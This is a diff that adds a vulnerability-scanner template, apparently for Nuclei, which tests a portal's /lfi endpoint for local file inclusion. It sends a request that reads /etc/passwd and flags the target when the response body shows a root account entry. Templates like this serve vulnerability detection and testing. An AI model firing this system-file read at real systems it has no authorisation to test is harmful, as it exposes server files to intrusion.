@@ -1,0 +1,21 @@
+id: portal-lfi-etc-passwd
+info:
+  name: Local File Inclusion via /lfi
+  author: randedet.co
+  severity: high
+  description: |
+    Endpoint /lfi membaca path file yang diberikan user secara langsung.
+  tags: lfi,path-traversal,portal,custom
+  classification:
+    cwe-id: CWE-22
+  reference:
+    - https://owasp.org/www-community/attacks/Path_Traversal
+http:
+  - method: GET
+    path:
+      - "{{BaseURL}}/lfi?file=/etc/passwd"
+    matchers:
+      - type: word
+        part: body
+        words:
+          - "root:x:0:0:"
